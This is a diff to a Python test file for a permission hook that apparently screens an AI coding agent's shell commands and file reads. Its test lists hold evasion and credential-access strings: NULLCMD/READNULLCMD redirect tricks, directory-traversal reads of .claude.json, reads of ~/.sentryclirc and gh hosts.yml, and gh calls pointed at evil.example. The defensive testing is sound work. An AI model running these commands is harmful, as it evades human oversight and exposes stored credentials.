@@ -38,6 +38,7 @@ ALLOW = [
     "find . -name '*.py' -type f | wc -l", "jq .a /tmp/x.json", "diff -u README.md /tmp/x", "python3 %s/scripts/memory-admission.py check --weight heavy" % MV,
 ]
 FALLTHROUGH = [
+    "READNULLCMD=sh; echo hi; < README.md", "NULLCMD=sh; echo hi; < README.md", "echo hi; < README.md", "MY_LOG=x; echo $MY_LOG", "REPLY=1; ls", "for MY_LOG in a; do echo hi; done",
     "cd zz; cd ../..; cat .claude.json", "cd zz || cd ../..; cat .claude.json", "for x in 1 2; do cd ..; done; cat .claude.json", "cat ~+/../../.claude.json",
     "cd ~; cd /tmp; cat ~-/.claude.json", "cdpath=~/.config; cd gh; cat hosts.yml", "path=/tmp/x; ls", "GH_HOST=evil.example; gh pr view 1 --repo o/r",
     "RIPGREP_CONFIG_PATH=/x; ls", "gh pr view https://evil.example/o/r/pull/1", "gh pr view 1 --repo evil.example/o/r", "cat ~/.sentryclirc",
@@ -155,6 +156,13 @@ class OtherTools(unittest.TestCase):
         self.assertEqual(decide("Read", file_path="/x/app/.env"), "ask")
         self.assertTrue(decide("Read", file_path=str(ROOT / ".env.example")))
         self.assertIsNone(decide("Read", file_path="/etc/hosts"))  # outside the project roots: the normal decision applies
+
+    def test_claude_docs_are_readable_secrets_are_not(self):
+        h = os.path.expanduser("~/.claude")
+        self.assertTrue(decide("Read", file_path=h + "/skills/x/SKILL.md"))
+        self.assertTrue(decide("Read", file_path=h + "/projects/-Users-x/memory/MEMORY.md"))
+        self.assertEqual(decide("Read", file_path=h + "/settings.json"), "ask")
+        self.assertEqual(decide("Read", file_path=h + "/skills/../settings.json"), "ask")
 
     def test_internal_and_jira(self):
         for tool in ("ScheduleWakeup", "ReadNotifications", "ToolSearch"):
